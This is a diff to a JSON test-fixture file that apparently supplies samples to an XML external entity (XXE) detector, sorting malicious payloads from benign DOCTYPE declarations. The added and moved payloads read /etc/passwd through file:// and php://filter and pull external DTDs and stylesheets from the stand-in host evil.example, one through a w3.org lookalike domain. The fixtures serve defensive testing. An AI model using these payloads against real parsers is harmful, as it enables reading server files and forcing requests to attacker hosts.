@@ -90,11 +90,11 @@
   "xxe.ext_dtd": [
    [
     "_raw",
-    "<!DOCTYPE foo SYSTEM \"http://evil.example/x.dtd\"><foo/>"
+    "<!DOCTYPE foo PUBLIC \"x\" \"file:///etc/passwd\"><foo/>"
    ],
    [
     "_raw",
-    "<!DOCTYPE foo PUBLIC \"x\" \"file:///etc/passwd\"><foo/>"
+    "<!DOCTYPE foo SYSTEM \"php://filter/resource=/etc/passwd\"><foo/>"
    ]
   ],
   "xxe.entity_scheme": [
@@ -111,6 +111,16 @@
    [
     "_raw",
     "<?xml-stylesheet type=\"text/xsl\" href=\"http://evil.example/x.xsl\"?><x/>"
+   ]
+  ],
+  "xxe.ext_dtd_http": [
+   [
+    "_raw",
+    "<!DOCTYPE foo SYSTEM \"http://evil.example/x.dtd\"><foo/>"
+   ],
+   [
+    "_raw",
+    "<!DOCTYPE foo SYSTEM \"http://www.w3.org.evil.example/x.dtd\"><foo/>"
    ]
   ]
  },
@@ -181,6 +191,14 @@
   [
    "_raw",
    "<?xml-stylesheet type=\"text/xsl\" href=\"/feed.xsl\"?><rss/>"
+  ],
+  [
+   "_raw",
+   "<?xml version=\"1.0\"?><!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\"><plist version=\"1.0\"><dict/></plist>"
+  ],
+  [
+   "_raw",
+   "<!DOCTYPE web-app PUBLIC \"-//Sun Microsystems, Inc.//DTD Web Application 2.3//EN\" \"http://java.sun.com/dtd/web-app_2_3.dtd\"><web-app/>"
   ]
  ]
 }
